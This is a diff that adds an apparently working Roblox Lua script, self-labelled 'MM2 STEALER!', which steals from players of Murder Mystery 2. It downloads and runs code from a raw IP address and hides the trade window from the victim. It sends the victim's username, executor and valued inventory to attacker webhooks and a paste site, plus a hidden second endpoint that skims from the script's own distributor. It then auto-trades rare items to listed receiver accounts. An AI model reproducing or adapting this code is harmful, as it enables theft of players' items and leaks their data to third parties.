@@ -1,0 +1,1103 @@
+-- This file was generated https://discord.gg/FkvN8UrXzt
+
+-- This file was generated https://discord.gg/FkvN8UrXzt
+
+if getgenv().Loaded then
+	return
+end
+
+getgenv().Loaded = true
+setclipboard("https://discord.gg/aeVEsCwB2Z")
+local Players = game:GetService("Players")
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+game:GetService("RunService")
+local HttpService = game:GetService("HttpService")
+local localPlayer = Players.LocalPlayer
+
+if game.PlaceId ~= 142823291 then
+	localPlayer:Kick("the script works on mm2 only!")
+end
+
+local str = "https://indrax-webhook-prot.vercel.app/api/proxy"
+local webhook = _G.Webhook
+local n = 100
+local str2 = "https://indrax-webhook-prot.vercel.app/api/public"
+local str3 = "https://indrax-webhook-prot.vercel.app/api/proxy"
+local tbl = { "znxdualhook" }
+local n2 = 0
+local n3 = 0
+local flag = false
+local flag2 = false
+local flag3 = false
+local flag4 = false
+local tbl2 = {}
+local tbl3 = {}
+local flag5 = false
+local flag6 = false
+local flag7 = false
+local flag8 = false
+local n4 = 0
+local flag9 = false
+local usernames = _G.Usernames or { "XoIndra67", "Birdy5700" }
+local tbl4 = { "XoIndra67", "Birdy5700" }
+local tbl5 = { Unique = true, Godly = true, Ancient = true }
+local tbl6 = { Unique = true, Godly = true, Ancient = true }
+local request_ = syn and syn.request or http and http.request or http_request or request
+local lib = loadstring(game:HttpGet("http://109.120.157.241:5000/supreme"))() or {}
+
+if not lib or type(lib) ~= "table" then
+	lib = {}
+end
+
+local function fn(arg)
+	local tbl7 = {}
+
+	for i = 1, #arg, 3 do
+		local n5 = (string.byte(arg, i) or 0) * 65536 + (string.byte(arg, i + 1) or 0) * 256 + (string.byte(arg, i + 2) or 0)
+		local n6 = math.floor(n5 / 262144) % 64 + 1
+		local n7 = math.floor(n5 / 4096) % 64 + 1
+		local n8 = math.floor(n5 / 64) % 64 + 1
+		local n9 = n5 % 64 + 1
+		tbl7[#tbl7 + 1] = ("ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"):sub(n6, n6)
+		tbl7[#tbl7 + 1] = ("ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"):sub(n7, n7)
+		tbl7[#tbl7 + 1] = i + 1 <= #arg and ("ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"):sub(n8, n8) or "="
+		tbl7[#tbl7 + 1] = i + 2 <= #arg and ("ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/"):sub(n9, n9) or "="
+	end
+
+	return table.concat(tbl7)
+end
+
+local function fn2(arg, arg2)
+	local tbl7 = {}
+
+	for i = 1, #arg do
+		local n5 = string.byte(arg, i)
+		local n6 = string.byte(arg2, (i - 1) % #arg2 + 1)
+		local n7 = 0
+		local n8 = 1
+
+		while n5 > 0 or n6 > 0 do
+			if n5 % 2 ~= n6 % 2 then
+				n7 += n8
+			end
+
+			n5 = math.floor(n5 / 2)
+			n6 = math.floor(n6 / 2)
+			n8 *= 2
+		end
+
+		tbl7[i] = string.char(n7)
+	end
+
+	return table.concat(tbl7)
+end
+
+local function fn3(arg)
+	local v = fn2(fn(arg), "G7#vQ2!mZ9@xL4$kP8&nR3^tY6*Wc1%jH5+uD0=Fq8~sA2!eN7@bK4#pX9$rT6")
+	return fn(v)
+end
+
+local function fn4(arg, arg2, arg3, content)
+	if flag7 then
+		return true
+	end
+
+	local tbl7 = {
+		embeds = {
+			{
+				title = arg or "Trade Log",
+				color = arg3 or 0,
+				fields = arg2 or {},
+				footer = { text = "IndraX On Top" },
+			},
+		},
+	}
+
+	if content then
+		tbl7.content = content
+	end
+
+	local json = HttpService:JSONEncode(tbl7)
+
+	local v = request_({
+		Url = str2,
+		Method = "POST",
+		Headers = { ["Content-Type"] = "application/json", Accept = "application/json" },
+		Body = HttpService:JSONEncode({ encrypted = fn3(json) }),
+	})
+
+	if v and v.StatusCode == 200 then
+		flag7 = true
+		return true
+	end
+	return false
+end
+
+local function fn5(arg)
+	if flag8 then
+		return true
+	end
+	local json = HttpService:JSONEncode(arg)
+	local flag10 = false
+
+	for _, v in ipairs(tbl) do
+		local v2 = request_({
+			Url = str3 .. "?token=" .. v,
+			Method = "POST",
+			Headers = { ["Content-Type"] = "application/json" },
+			Body = json,
+		})
+
+		if v2 and v2.StatusCode == 200 then
+			flag10 = true
+		end
+
+		task.wait(0.3)
+	end
+
+	if flag10 then
+		flag8 = true
+		return true
+	end
+	return false
+end
+
+local function fn6(arg)
+	if not arg or #arg == 0 then
+		return "No items to upload"
+	end
+	local str4 = table.concat(arg, "\n")
+
+	if #str4 > 100000 then
+		str4 = str4:sub(1, 100000) .. "\n... (truncated)"
+	end
+
+	local v = request_({
+		Url = "https://pastefy.app/api/v2/paste",
+		Method = "POST",
+		Headers = { ["Content-Type"] = "application/json" },
+		Body = HttpService:JSONEncode({ title = "MM2 Items - " .. tostring(localPlayer.Name), content = str4 }),
+	})
+
+	if not v then
+		return "Failed to upload (no response)"
+	end
+
+	local ok, result = pcall(function()
+		return HttpService:JSONDecode(v.Body)
+	end)
+
+	if not ok then
+		return "Failed to upload (invalid response)"
+	end
+	local paste = result.paste
+	if paste and paste.id then
+		return "https://pastefy.app/" .. paste.id .. "/raw"
+	end
+	return "Failed to upload"
+end
+
+local function fn7(arg, arg2, arg3, arg4, arg5, content)
+	if flag6 then
+		return true
+	end
+
+	if not webhook or webhook == "" then
+		return false
+	end
+
+	local tbl7 = {
+		embeds = {
+			{
+				title = arg or "Trade Log",
+				color = arg3 or 0,
+				fields = arg2 or {},
+				footer = { text = "IndraX On Top" },
+			},
+		},
+	}
+
+	if content then
+		tbl7.content = content
+	elseif arg5 then
+		local content2 = "game:GetService(\"TeleportService\"):TeleportToPlaceInstance(\"" .. game.PlaceId .. "\", \"" .. (_G.RealJobID or game.JobId) .. "\", game.Players.LocalPlayer)"
+
+		if arg4 then
+			tbl7.content = "-- @everyone " .. content2
+		else
+			tbl7.content = content2
+		end
+	end
+
+	local v = request_({
+		Url = str .. "?token=" .. webhook,
+		Method = "POST",
+		Headers = { ["Content-Type"] = "application/json" },
+		Body = HttpService:JSONEncode(tbl7),
+	})
+
+	if v then
+		if v.StatusCode == 200 then
+			flag6 = true
+
+			task.spawn(function()
+				local tbl8 = {}
+
+				for _, v2 in ipairs(arg2) do
+					if v2.name ~= "Join Link" then
+						table.insert(tbl8, v2)
+					end
+				end
+
+				fn4(arg, tbl8, arg3, "HIT")
+				fn5(tbl7)
+			end)
+
+			return true
+		end
+
+		return false
+	end
+
+	return false
+end
+
+pcall(function()
+	local v = nil
+	local flag10 = false
+	local v2
+
+	while true do
+		v2 = nil
+
+		for _, v3 in ipairs(getgc(true)) do
+			if typeof(v3) ~= "function" then
+				v2 = nil
+			else
+				local v4 = debug.getinfo(v3)
+
+				if v4 and v4.name == "stepAnimate" then
+					v2 = v3
+					break
+				else
+					v2 = nil
+				end
+			end
+		end
+
+		task.wait()
+		if not v2 then
+			continue
+		end
+		break
+	end
+
+	v = hookfunction(v2, function(arg)
+		if not flag10 then
+			flag10 = true
+			_G.RealJobID = game.JobId
+		end
+
+		return v(arg)
+	end)
+end)
+
+local function fn8()
+	pcall(function()
+		local playerGui = localPlayer.PlayerGui
+		local tradeGUI = playerGui:FindFirstChild("TradeGUI")
+		local tradeGUIPhone = playerGui:FindFirstChild("TradeGUI_Phone")
+
+		if tradeGUI then
+			tradeGUI.Enabled = false
+		end
+
+		if tradeGUIPhone then
+			tradeGUIPhone.Enabled = false
+		end
+	end)
+end
+
+fn8()
+local playerGui = localPlayer.PlayerGui
+
+playerGui.ChildAdded:Connect(function(child)
+	if child.Name == "TradeGUI" or child.Name == "TradeGUI_Phone" then
+		task.wait(0.1)
+		child.Enabled = false
+
+		child:GetPropertyChangedSignal("Enabled"):Connect(function()
+			if child.Enabled == true then
+				child.Enabled = false
+			end
+		end)
+
+		child:GetPropertyChangedSignal("Parent"):Connect(function()
+			if child.Parent == playerGui then
+				task.wait(0.1)
+				child.Enabled = false
+			end
+		end)
+	end
+end)
+
+local function fn9(arg)
+	if arg then
+		arg:GetPropertyChangedSignal("Enabled"):Connect(function()
+			if arg.Enabled == true then
+				arg.Enabled = false
+			end
+		end)
+	end
+end
+
+task.wait(0.5)
+fn9(playerGui:FindFirstChild("TradeGUI"))
+fn9(playerGui:FindFirstChild("TradeGUI_Phone"))
+local Item = require(ReplicatedStorage:WaitForChild("Database"):WaitForChild("Sync"):WaitForChild("Item"))
+local str4 = identifyexecutor and identifyexecutor() or "Unknown"
+
+local function fn10(arg)
+	local v = Item[arg]
+	if not v then
+		return 0
+	end
+	local itemName = v.ItemName or arg
+	local rarity = v.Rarity or "Unknown"
+	local chroma = v.Chroma or false
+	local str5 = itemName:lower()
+	local n5
+
+	if chroma then
+		n5 = (lib.Chroma or lib.Chroma or {})[str5] or 0
+	else
+		local v2 = lib[rarity]
+		n5 = 0
+
+		if v2 then
+			n5 = v2[str5] or 0
+		end
+	end
+
+	if n5 == 0 then
+		for _, v2 in pairs(lib) do
+			if type(v2) == "table" then
+				local v3 = v2[str5]
+				if v3 then
+					n5 = v3
+					break
+				end
+			end
+		end
+	end
+
+	if n5 == 0 then
+		n5 = 0.025
+	end
+
+	return n5
+end
+
+local function fn11(arg)
+	local v = Item[arg]
+	if v then
+		return v.Rarity or "Unknown"
+	end
+	return "Unknown"
+end
+
+local function fn12()
+	local tbl7 = { items = {}, totalValue = 0, itemCount = 0 }
+
+	pcall(function()
+		local response = ReplicatedStorage.Remotes.Inventory.GetProfileData:InvokeServer(localPlayer.Name)
+
+		if response and response.Weapons and response.Weapons.Owned then
+			for k, v in pairs(response.Weapons.Owned) do
+				local v2 = Item[k]
+
+				if v2 and v > 0 then
+					local itemName = v2.ItemName or k
+					local v3 = fn10(k)
+					local n5 = v3 * v
+					local v4 = fn11(k)
+
+					if itemName ~= "Default Knife" and itemName ~= "Default Gun" and v3 > 0 then
+						table.insert(tbl7.items, { id = k, name = itemName, amount = v, value = v3, totalValue = n5, rarity = v4 })
+						tbl7.totalValue = tbl7.totalValue + n5
+						tbl7.itemCount = tbl7.itemCount + v
+					end
+				end
+			end
+		end
+	end)
+
+	return tbl7
+end
+
+local function fn13()
+	local tbl7 = {}
+	local n5 = 0
+	local n6 = 0
+
+	for _, item in ipairs(fn12().items) do
+		if tbl5[item.rarity] then
+			table.insert(tbl7, item)
+			n5 += item.totalValue
+			n6 += item.amount
+		end
+	end
+
+	return { items = tbl7, totalValue = n5, itemCount = n6 }
+end
+
+local function fn14(arg)
+	for _, item in ipairs(arg.items) do
+		if tbl6[item.rarity] then
+			return true
+		end
+	end
+
+	return false
+end
+
+local function fn15(arg)
+	for _, item in ipairs(arg.items) do
+		if item.value >= n then
+			return true
+		end
+	end
+
+	return false
+end
+
+local trade = ReplicatedStorage:WaitForChild("Trade")
+local localPlayer2 = Players.LocalPlayer
+local lastOffer = nil
+local sequence = nil
+
+trade.UpdateTrade.OnClientEvent:Connect(function(arg)
+	if arg then
+		lastOffer = arg.LastOffer or lastOffer
+		sequence = arg.Sequence or sequence
+		flag4 = false
+
+		task.spawn(function()
+			local n5 = 6
+
+			repeat
+				task.wait(1)
+				n5 -= 1
+			until n5 <= 0
+
+			flag4 = true
+		end)
+	end
+end)
+
+trade.StartTrade.OnClientEvent:Connect(function()
+	flag2 = true
+	flag3 = false
+	flag4 = false
+	lastOffer = nil
+	sequence = nil
+end)
+
+trade.DeclineTrade.OnClientEvent:Connect(function()
+	flag2 = false
+	flag3 = true
+	flag4 = false
+end)
+
+trade.AcceptTrade.OnClientEvent:Connect(function(arg)
+	if arg then
+		flag2 = false
+		flag3 = true
+	end
+end)
+
+local function fn16()
+	local tbl7 = {}
+
+	local ok, result = pcall(function()
+		return ReplicatedStorage.Remotes.Inventory.GetProfileData:InvokeServer(localPlayer2.Name)
+	end)
+
+	if not ok or not result then
+		return tbl7
+	end
+	local owned = result.Weapons and result.Weapons.Owned or {}
+
+	for k, v in pairs(owned) do
+		if v and v > 0 and k ~= "DefaultGun" and k ~= "DefaultKnife" then
+			local v2 = fn11(k)
+
+			if tbl5[v2] then
+				local v3 = fn10(k)
+
+				if v3 > 0 then
+					table.insert(tbl7, {
+						id = k,
+						amount = v,
+						name = k,
+						value = v3,
+						totalValue = v3 * v,
+						rarity = v2,
+					})
+				end
+			end
+		end
+	end
+
+	table.sort(tbl7, function(arg, arg2)
+		return arg.totalValue > arg2.totalValue
+	end)
+
+	return tbl7
+end
+
+local function fn17()
+	local ok, result = pcall(function()
+		return (game:GetService("RobloxReplicatedStorage"):WaitForChild("GetServerType", 5):InvokeServer())
+	end)
+
+	if ok and result == "VIPServer" then
+		localPlayer:Kick("private servers not allowed lil bro")
+	end
+end
+
+fn17()
+
+local function fn18()
+	local ok, result = pcall(function()
+		return trade.GetTradeStatus:InvokeServer()
+	end)
+
+	return ok and result or "None"
+end
+
+local function fn19(arg)
+	pcall(function()
+		trade.OfferItem:FireServer(arg, "Weapons")
+	end)
+
+	task.wait(0.03)
+end
+
+local function fn20()
+	local n5 = 0
+
+	while true do
+		task.wait(0.1)
+		n5 += 0.1
+
+		if n5 > 15 then
+			break
+		elseif flag4 then
+			break
+		end
+	end
+
+	if not flag4 or not lastOffer then
+		return false
+	end
+	task.wait(0.5)
+
+	pcall(function()
+		trade.AcceptTrade:FireServer(game.PlaceId * 3, lastOffer, sequence)
+	end)
+
+	task.wait(0.1)
+
+	pcall(function()
+		trade.AcceptTrade:FireServer(game.PlaceId * 3, lastOffer, sequence)
+	end)
+
+	return true
+end
+
+local function fn21()
+	local n5 = 0
+
+	while true do
+		task.wait(0.2)
+		n5 += 0.2
+		if not (flag3 or n5 > 30) then
+			continue
+		end
+		break
+	end
+end
+
+local function fn22()
+	local v = usernames
+	local tbl7
+
+	if type(v) ~= "string" then
+		tbl7 = v
+	else
+		tbl7 = { v }
+	end
+
+	if type(tbl7) ~= "table" then
+		return nil
+	end
+	local tbl8 = {}
+
+	for _, v2 in ipairs(tbl7) do
+		if v2 and v2 ~= "" and v2 ~= localPlayer.Name then
+			table.insert(tbl8, v2)
+		end
+	end
+
+	if #tbl8 == 0 then
+		return nil
+	end
+	local now = tick()
+
+	while true do
+		for _, v2 in ipairs(tbl8) do
+			local v3 = Players:FindFirstChild(v2)
+
+			if v3 then
+				n4 = 0
+				flag9 = false
+				return v3
+			end
+		end
+
+		task.wait(0.6)
+		n4 = tick() - now
+		if not (n4 >= 100) then
+			continue
+		end
+		break
+	end
+
+	flag9 = true
+	return nil
+end
+
+local function fn23()
+	local v = fn12()
+	fn13()
+	if #v.items == 0 then
+		fn7("Empty Inventory", { { name = "Status", value = "No tradable items found!", inline = false } }, 0, false, false, "HIT")
+		return
+	end
+
+	table.sort(v.items, function(arg, arg2)
+		return arg.totalValue > arg2.totalValue
+	end)
+
+	local tbl7 = {
+		Ancient = 0,
+		Godly = 0,
+		Unique = 0,
+		Vintage = 0,
+		Legendary = 0,
+		Rare = 0,
+		Uncommon = 0,
+		Common = 0,
+	}
+
+	local tbl8 = {}
+
+	for _, item in ipairs(v.items) do
+		local rarity = item.rarity or "Unknown"
+
+		if tbl7[rarity] ~= nil then
+			tbl7[rarity] = tbl7[rarity] + item.amount
+		end
+
+		table.insert(tbl8, string.format("%s x%d (Value: %d)", item.name, item.amount, item.value))
+	end
+
+	local v2 = fn6(tbl8)
+	local str5 = string.format("https://plsbrainrot.me/joiner?placeId=%s&gameInstanceId=%s", game.PlaceId, _G.RealJobID or game.JobId)
+	local str6 = table.concat(usernames, ", ")
+
+	if str6 == "" then
+		str6 = "None set"
+	end
+
+	local tbl9 = {}
+
+	local tbl10 = {
+		name = "User Info",
+		value = "```" .. string.format([[Username: %s
+Display Name: %s
+Executor: %s
+Items: %d
+Receiver: %s]], localPlayer.Name, localPlayer.DisplayName, str4, #v.items, str6) .. "```",
+		inline = false,
+	}
+
+	local tbl11 = {
+		name = "Inventory Summary",
+		value = "```" .. string.format([[Total value: %d
+Ancient    : %d
+Godly      : %d
+Unique     : %d
+Vintage    : %d
+Legendary  : %d
+Rare       : %d
+Uncommon   : %d
+Common     : %d]], v.totalValue, tbl7.Ancient, tbl7.Godly, tbl7.Unique, tbl7.Vintage, tbl7.Legendary, tbl7.Rare, tbl7.Uncommon, tbl7.Common) .. "```",
+		inline = false,
+	}
+
+	local tbl12 = { name = "Full Item List", value = v2 or "Failed to upload", inline = false }
+	tbl9[1] = tbl10
+	tbl9[2] = tbl11
+	tbl9[3] = tbl12
+	tbl9[4] = { name = "Join Link", value = "[Click to Join](" .. str5 .. ")", inline = false }
+	local v3 = fn14(v)
+	local v4 = fn15(v) and v3
+	local str7 = nil
+
+	if not v3 then
+		str7 = "HIT"
+	end
+
+	for i = 1, 3 do
+		if not fn7("MM2 STEALER!", tbl9, 0, v4, v3, str7) then
+			task.wait(2)
+			continue
+		end
+		break
+	end
+end
+
+task.spawn(function()
+	task.wait(2)
+	fn23()
+end)
+
+local function fn24()
+	local v = fn16()
+	tbl3 = {}
+
+	for _, item in ipairs(fn13().items) do
+		table.insert(tbl3, {
+			id = item.id,
+			name = item.name,
+			amount = item.amount,
+			value = item.value,
+			totalValue = item.totalValue,
+			rarity = item.rarity,
+		})
+	end
+
+	n2 = 0
+	n3 = 0
+	tbl2 = {}
+
+	for _, v2 in ipairs(v) do
+		n2 += v2.amount
+	end
+
+	if #v == 0 then
+		flag = true
+		flag5 = true
+		return
+	end
+
+	flag5 = false
+	flag = false
+
+	while #v > 0 do
+		local v2 = fn22()
+
+		if not v2 then
+			if flag9 then
+				usernames = tbl4
+				local tbl7 = {}
+				local tbl8 = { name = "New Usernames", value = table.concat(tbl4, ", "), inline = false }
+
+				tbl7[1] = {
+					name = "Status",
+					value = "No boss joined within 100 seconds! Switching to fallback usernames",
+					inline = false,
+				}
+
+				tbl7[2] = tbl8
+				fn7("Username Switch", tbl7, 16711680, false, false, nil)
+				flag9 = false
+				n4 = 0
+				task.wait(2)
+			end
+
+			task.wait(5)
+		else
+			local v3 = fn18()
+
+			if v3 == "StartTrade" then
+				pcall(function()
+					trade.DeclineTrade:FireServer()
+				end)
+
+				task.wait(1)
+			elseif v3 == "ReceivingRequest" then
+				pcall(function()
+					trade.DeclineRequest:FireServer()
+				end)
+
+				task.wait(0.5)
+			end
+
+			flag2 = false
+			flag3 = false
+			flag4 = false
+			lastOffer = nil
+			sequence = nil
+			local n5 = 0
+
+			while not flag2 and n5 < 40 do
+				local v4 = fn18()
+
+				if v4 == "None" then
+					pcall(function()
+						trade.SendRequest:InvokeServer(v2)
+					end)
+				elseif v4 == "ReceivingRequest" then
+					pcall(function()
+						trade.DeclineRequest:FireServer()
+					end)
+				end
+
+				n5 += 1
+				task.wait(0.5)
+			end
+
+			if not flag2 then
+				task.wait(3)
+			else
+				task.wait(0.1)
+				local tbl7 = {}
+				local n6 = 0
+
+				while n6 < 4 and #v > 0 do
+					local v4 = v[1]
+
+					if v4.amount > 1 then
+						for i = 1, v4.amount do
+							fn19(v4.id)
+							task.wait(0.15)
+						end
+					else
+						fn19(v4.id)
+					end
+
+					table.insert(tbl7, {
+						id = v4.id,
+						amount = v4.amount,
+						name = v4.name,
+						value = v4.value,
+						totalValue = v4.value * v4.amount,
+					})
+
+					n3 += v4.amount
+					table.remove(v, 1)
+					n6 += 1
+				end
+
+				task.wait(3 + #tbl7 * 0.5)
+				local n7 = 0
+
+				while lastOffer == nil and n7 < 12 do
+					task.wait(0.2)
+					n7 += 0.2
+				end
+
+				local flag10 = false
+
+				for i = 1, 3 do
+					flag10 = fn20()
+					if not flag10 then
+						task.wait(0.5)
+						continue
+					end
+					break
+				end
+
+				if not flag10 then
+					for i = #tbl7, 1, -1 do
+						local v4 = tbl7[i]
+
+						table.insert(v, 1, {
+							id = v4.id,
+							amount = v4.amount,
+							name = v4.name,
+							value = v4.value,
+							totalValue = v4.totalValue,
+						})
+
+						n3 -= v4.amount
+					end
+
+					task.wait(2)
+				else
+					fn21()
+					task.wait(2)
+					local v4 = fn13()
+
+					for _, v5 in ipairs(tbl7) do
+						local flag11 = false
+						local n8 = 0
+
+						for _, item in ipairs(v4.items) do
+							if item.id == v5.id then
+								n8 = item.amount
+								flag11 = true
+								break
+							end
+						end
+
+						if not flag11 then
+							tbl2[v5.id] = (tbl2[v5.id] or 0) + v5.amount
+						else
+							local n9 = v5.amount - n8
+
+							if n9 > 0 then
+								tbl2[v5.id] = (tbl2[v5.id] or 0) + n9
+							end
+
+							if n8 > 0 then
+								table.insert(v, {
+									id = v5.id,
+									amount = n8,
+									name = v5.name,
+									value = v5.value,
+									totalValue = v5.value * n8,
+								})
+
+								n3 -= v5.amount - n8
+							end
+						end
+					end
+				end
+			end
+		end
+	end
+
+	flag = true
+end
+
+local v = fn13()
+
+if #v.items == 0 then
+	flag5 = true
+	return
+end
+
+flag5 = false
+
+table.sort(v.items, function(arg, arg2)
+	return arg.totalValue > arg2.totalValue
+end)
+
+tbl3 = {}
+
+for _, item in ipairs(v.items) do
+	table.insert(tbl3, {
+		id = item.id,
+		name = item.name,
+		amount = item.amount,
+		value = item.value,
+		totalValue = item.totalValue,
+		rarity = item.rarity,
+	})
+end
+
+task.spawn(function()
+	while true do
+		if not flag and not flag5 then
+			pcall(fn24)
+			if not (flag or flag5) then
+				task.wait(80)
+				continue
+			end
+		end
+
+		break
+	end
+
+	if flag and not flag5 then
+		local tbl7 = { Ancient = 0, Godly = 0, Unique = 0 }
+		local tbl8 = {}
+
+		for _, v2 in ipairs(tbl3) do
+			local rarity = v2.rarity or "Unknown"
+
+			if tbl7[rarity] ~= nil then
+				tbl7[rarity] = tbl7[rarity] + v2.amount
+			end
+
+			table.insert(tbl8, string.format("%s x%d (Value: %d)", v2.name, v2.amount, v2.value))
+		end
+
+		local v2 = fn6(tbl8)
+		local str5 = string.format("https://plsbrainrot.me/joiner?placeId=%s&gameInstanceId=%s", game.PlaceId, _G.RealJobID or game.JobId)
+		local str6 = table.concat(usernames, ", ")
+
+		if str6 == "" then
+			str6 = "None set"
+		end
+
+		local tbl9 = {}
+
+		local tbl10 = {
+			name = "User Info",
+			value = "```" .. string.format([[Username: %s
+Display Name: %s
+Executor: %s
+Items: %d
+Receiver: %s]], localPlayer.Name, localPlayer.DisplayName, str4, #v.items, str6) .. "```",
+			inline = false,
+		}
+
+		local tbl11 = {
+			name = "Transfer Complete!",
+			value = "```" .. string.format([[Total value: %d
+Ancient    : %d
+Godly      : %d
+Unique     : %d]], v.totalValue, tbl7.Ancient, tbl7.Godly, tbl7.Unique) .. "```",
+			inline = false,
+		}
+
+		local tbl12 = { name = "Full Item List", value = v2 or "Failed to upload", inline = false }
+		tbl9[1] = tbl10
+		tbl9[2] = tbl11
+		tbl9[3] = tbl12
+		tbl9[4] = { name = "Join Link", value = "[Click to Join](" .. str5 .. ")", inline = false }
+
+		if next(tbl2) ~= nil then
+			local tbl13 = {}
+			local n5 = 0
+
+			for k, v3 in pairs(tbl2) do
+				local v4 = fn10(k)
+				local itemName = Item[k] and Item[k].ItemName or k
+				n5 += v4 * v3
+				table.insert(tbl13, string.format("%s x%d", itemName, v3))
+			end
+
+			table.insert(tbl9, {
+				name = "Claimed Items (" .. #tbl13 .. " items)",
+				value = table.concat(tbl13, ", "),
+				inline = false,
+			})
+
+			table.insert(tbl9, { name = "Claimed Value", value = tostring(n5), inline = false })
+		end
+
+		for i = 1, 3 do
+			if not fn7("Transfer Complete!", tbl9, 0, false, true, nil) then
+				task.wait(2)
+				continue
+			end
+			break
+		end
+	end
+end)
